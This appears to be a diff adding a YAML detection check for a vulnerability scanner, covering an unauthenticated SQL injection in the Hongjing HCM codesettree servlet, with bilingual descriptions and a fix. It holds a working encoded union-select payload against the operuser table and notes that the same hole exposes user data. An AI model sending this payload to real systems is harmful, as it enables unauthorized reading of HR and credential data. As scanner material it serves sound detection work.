@@ -1,0 +1,77 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0495
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /servlet/codesettree?flag=c&status=1&codesetid=1&parentid=-1&categories=$inj
+    Headers: ""
+    PostData: ""
+    AdditionalParams: $inj=~31~27~20union~20all~20select~20~27~31~27~2c~27tsstest123~27~20from~20operuser~20~2d~2d
+    Remark: 对 categories 参数提交 union 标记串，验证是否直接拼接进 SQL 并回显结果
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景HCM codesettree SQL注入
+    Description: |-
+      宏景 HCM 的 /servlet/codesettree 接口（未鉴权）把 categories 参数经 ~ 转义后直接拼进
+      SQL：~31~27 即 1'，可注入 union all select 从 operuser 表读取用户名等敏感数据并随分类树回显。
+      （**union 回显判定**）：注入 select '1','tsstest123' from operuser，响应树中出现标记串
+      tsstest123 即判定（表存在且注入成立，只读标记串不取真实数据）。
+      已知边界：operuser 表不存在/库非 SQL Server 语法兼容时报错不回显（漏报）；响应为树形 JSON，
+      标记串出现在节点文本中。
+    Solution: 升级宏景 HCM 到官方修复版本；codesettree 参数化查询；servlet 增加鉴权。
+    AffectedProducts: 宏景 HCM / 宏景智慧人力资源管理平台
+  en:
+    Name: Hongjing HCM codesettree SQL Injection
+    Description: |-
+      The /servlet/codesettree endpoint of Hongjing HCM (unauthenticated) concatenates the
+      categories parameter (tilde-escaped) into SQL: ~31~27 is 1', enabling union all select against the operuser
+      table with the result echoed in the category tree.
+      Judgment basis (**union echo judgment**): injecting select '1','tsstest123' from operuser — the marker in
+      the response tree confirms it (table exists and injection works; only a read-only marker, no real data).
+      Known limitations: a missing operuser table or a non-SQL-Server-compatible backend errors without echo
+      (miss); the response is tree JSON and the marker appears in node text.
+    Solution: Upgrade Hongjing HCM to the official fixed version; parameterize codesettree; add authentication to the servlet.
+    AffectedProducts: Hongjing HCM / Hongjing HR management platform
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
